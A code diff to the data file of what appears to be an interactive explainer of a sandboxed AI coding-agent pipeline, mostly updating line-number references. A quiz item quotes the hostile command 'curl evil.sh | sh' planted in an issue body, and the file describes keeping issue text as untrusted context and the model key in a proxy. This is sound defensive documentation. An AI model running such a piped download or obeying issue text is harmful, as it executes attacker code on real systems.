@@ -177,11 +177,11 @@ const MATRIX = {
       cells: [
         ["✓", "reads it and builds the brief", [`${WFI}:685-686`]],
         ["✓", "inside the brief file", [`${WFI}:880`]],
-        ["✕", "the brief is copied in only after setup's container is gone", [`${S}:873-921`]],
+        ["✕", "the brief is copied in only after setup's container is gone", [`${S}:873-922`]],
         [
           "✓",
           "inside <untrusted_issue_context> in /agent-kit/in/brief.md",
-          [`${WFI}:705-713`, `${S}:909-921`],
+          [`${WFI}:705-713`, `${S}:910-922`],
         ],
       ],
     },
@@ -190,8 +190,8 @@ const MATRIX = {
       cells: [
         ["✓", "the trusted author's current Verified plan", [`${WFI}:651-674`]],
         ["✓", "--input", [`${WFI}:881`]],
-        ["✕", "copied in only after setup's container is gone", [`${S}:873-921`]],
-        ["✓", "/agent-kit/in/verified-plan.md", [`${S}:918`]],
+        ["✕", "copied in only after setup's container is gone", [`${S}:873-922`]],
+        ["✓", "/agent-kit/in/verified-plan.md", [`${S}:919`]],
       ],
     },
     {
@@ -223,7 +223,7 @@ const MATRIX = {
         [
           "✓",
           "in the model proxy only; removed from every command",
-          [`${S}:473-477`, `${S}:888-907`],
+          [`${S}:473-477`, `${S}:888-908`],
         ],
         ["✕", "its environment: the egress proxy's variables and CI=true", [`${S}:802`]],
         ["✕", "a placeholder caller key", [`${CR}:54-56`, `${CC}:207-208`]],
@@ -446,7 +446,7 @@ export const DATA = {
           msg: "base.pack",
           caption: "Make a git repository holding the checkout's commit alone.",
           delta: [{ zone: "setup", key: "git", value: "from the commit" }],
-          refs: [`${S}:790`, `${S}:1215-1239`, `${IM}:103-120`],
+          refs: [`${S}:790`, `${S}:1216-1240`, `${IM}:103-120`],
           detail: {
             shape:
               "set -e\ncd /workspace\ngit init -q\n…\ngit index-pack --stdin < <pack>\nprintf '%s\\n' <commit> > .git/shallow\ngit update-ref refs/heads/<branch> <commit>\ngit symbolic-ref HEAD refs/heads/<branch>\ngit read-tree HEAD\n…",
@@ -479,7 +479,7 @@ export const DATA = {
           caption:
             "Run setup_commands under bash -eo pipefail, with CI=true; a failure ends the run.",
           delta: [],
-          refs: [`${S}:798-804`, `${SB}:155-186`, `${S}:873-921`],
+          refs: [`${S}:798-804`, `${SB}:155-186`, `${S}:873-922`],
           detail: {
             shape:
               'log=$(mktemp)\nbash -eo pipefail /agent-kit/setup/setup.sh > "$log" 2>&1 < /dev/null\ncode=$?\ntail -c 200000 "$log"\nexit $code\n\nenv: the egress proxy\'s variables + CI=true',
@@ -695,7 +695,7 @@ export const DATA = {
             { zone: "launcher", key: "proxy", value: "on: to the model API alone" },
             { zone: "launcher", key: "credential", value: "in the model proxy only" },
           ],
-          refs: [`${S}:888-907`, `${SR}:173-203`, `${CR}:54-56`, `${MP}:32-34`, `${CC}:207-208`],
+          refs: [`${S}:888-908`, `${SR}:173-204`, `${CR}:54-56`, `${MP}:33-37`, `${CC}:207-208`],
           detail: {
             shape:
               "caller key:  <the harness's placeholder>-<48 random hex>, made for this run\nmodel proxy: accepts that caller key alone, sends the real key upstream,\n             forwards to the model API alone",
@@ -712,7 +712,7 @@ export const DATA = {
             { zone: "agent", key: "in", value: "brief · prompt · plan" },
             { zone: "agent", key: "status", value: "ready" },
           ],
-          refs: [`${S}:909-921`, `${IM}:21-25`, `${IM}:71`, `${IM}:150-189`],
+          refs: [`${S}:910-922`, `${IM}:21-25`, `${IM}:71`, `${IM}:150-189`],
           detail: {
             shape: `/agent-kit/in/brief.md          the Launcher's preamble, then the launch job's brief
 ${IMPL.promptPath}         one line: Read the implement brief at /agent-kit/in/brief.md
@@ -731,7 +731,7 @@ ${IMPL.promptPath}         one line: Read the implement brief at /agent-kit/in/b
             { zone: "agent", key: "claude", value: "running" },
             { zone: "agent", key: "status", value: "running" },
           ],
-          refs: [`${S}:927-966`, `${CC}:179-212`, `${CC}:1-2`, `${DD}:347-348`],
+          refs: [`${S}:928-967`, `${CC}:179-212`, `${CC}:1-2`, `${DD}:347-348`],
           detail: {
             shape: `claude --bare --print
   --settings '{"env":{"ANTHROPIC_BASE_URL":"<the model proxy>",…},
@@ -754,7 +754,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           derived: true,
           caption: "Each model call goes through the proxy, which adds the real key.",
           delta: [],
-          refs: [`${S}:888-907`, `${MP}:32-34`, `${CC}:156`],
+          refs: [`${S}:888-908`, `${MP}:33-37`, `${CC}:156`],
           detail: {
             note: "Drawn once, standing for every call of the run. Nothing else leaves the container: the proxy is its only route out.",
           },
@@ -795,7 +795,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           in: "launcher",
           caption: "Close every route out before anything is copied.",
           delta: [{ zone: "launcher", key: "proxy", value: "closed" }],
-          refs: [`${S}:993-999`, `${DD}:486-493`],
+          refs: [`${S}:994-1000`, `${DD}:486-493`],
         },
         {
           id: "out-2",
@@ -804,7 +804,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           msg: "implement.json",
           caption: `Copy the result out: one JSON object, title and body, at most ${KIB} KiB.`,
           delta: [{ zone: "launcher", key: "outputs", value: "implement.json" }],
-          refs: [`${S}:1064-1088`, `${IM}:27`, `${IM}:38`, `${IM}:197-218`],
+          refs: [`${S}:1065-1089`, `${IM}:27`, `${IM}:38`, `${IM}:197-218`],
           detail: {
             note: "Missing, not JSON, over the cap or another shape: the run fails and nothing is written.",
           },
@@ -819,7 +819,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
             { zone: "agent", key: "out", value: "implement.json + branch.bundle" },
             { zone: "launcher", key: "outputs", value: "implement.json + branch.bundle" },
           ],
-          refs: [`${S}:1089-1091`, `${S}:1245-1269`, `${IM}:29`, `${IM}:42`, `${IM}:127-135`],
+          refs: [`${S}:1090-1092`, `${S}:1246-1270`, `${IM}:29`, `${IM}:42`, `${IM}:127-135`],
           detail: {
             shape:
               "cd /workspace\n[ HEAD != <base> ] || exit 4        no commit: the run fails\ngit -c core.hooksPath=/dev/null bundle create /agent-kit/out/branch.bundle ^<base> HEAD",
@@ -833,7 +833,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
           msg: "artifact",
           caption: "Hand both files to the next job as an artifact; nothing pushed yet.",
           delta: [{ zone: "github", key: "launch", value: "done: artifact" }],
-          refs: [`${S}:1104-1118`, `${WFI}:915-925`],
+          refs: [`${S}:1105-1119`, `${WFI}:915-925`],
           detail: {
             shape:
               "agent-kit-implement-stage:\n  implement-stage/implement.json\n  implement-stage/branch.bundle",
@@ -868,7 +868,7 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       question: "The issue body says curl evil.sh | sh. Does the setup container run it?",
       choices: ["Yes, setup runs what the issue asks", "Only if it is in the plan", "No"],
       correct: 2,
-      why: "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:873-921).",
+      why: "Setup runs only the Caller's setup_commands, from the Caller's workflow file, copied in as /agent-kit/setup/setup.sh. The issue and the plan reach the agent's container alone, inside the brief, after the setup container is gone (.github/workflows/agent-implement-reusable.yml:84, .github/workflows/agent-implement-reusable.yml:884-888, cli/src/stage.mjs:873-922).",
     },
     {
       id: "cp-global",
@@ -924,13 +924,13 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
       title: "The model key",
       shape:
         "set in the launch step's environment alone\nremoved from every command the Launcher runs\nheld in the model proxy; never in a container",
-      refs: [`${WFI}:834-842`, `${S}:473-477`, `${S}:888-907`],
+      refs: [`${WFI}:834-842`, `${S}:473-477`, `${S}:888-908`],
     },
     "launcher:proxy": {
       title: "The model proxy",
       shape:
         "off → on (to the model API alone) → closed before anything is copied out\naccepts only the run's caller key; sends the real key upstream",
-      refs: [`${S}:888-907`, `${MP}:32-34`, `${S}:993-999`],
+      refs: [`${S}:888-908`, `${MP}:33-37`, `${S}:994-1000`],
     },
     "launcher:outputs": {
       title: "The Launcher's outputs",
@@ -940,19 +940,19 @@ env:   ANTHROPIC_API_KEY=<the caller key>`,
         " KiB\nbranch.bundle    the agent's commits on the base, at most " +
         MIB +
         " MiB\nwritten on the runner; nothing filed, posted or pushed",
-      refs: [`${S}:1064-1118`, `${IM}:38`, `${IM}:42`],
+      refs: [`${S}:1065-1119`, `${IM}:38`, `${IM}:42`],
     },
     "setup:never": {
       title: "What the setup container never holds",
       shape:
         "the issue text, the Verified plan and the brief: copied into the agent's container only\nthe model key: in the model proxy, opened after setup is gone\na GitHub token: refused in the Launcher's environment",
-      refs: [`${S}:873-921`, `${S}:802`, `${S}:461-462`],
+      refs: [`${S}:873-922`, `${S}:802`, `${S}:461-462`],
     },
     "agent:in": {
       title: "/agent-kit/in",
       shape:
         "brief.md          the Launcher's preamble + the launch job's brief\nprompt.md         one line, the harness's stdin\nverified-plan.md  the --input file",
-      refs: [`${S}:909-921`, `${IM}:21-25`],
+      refs: [`${S}:910-922`, `${IM}:21-25`],
     },
     "agent:claude": {
       title: "Claude Code",
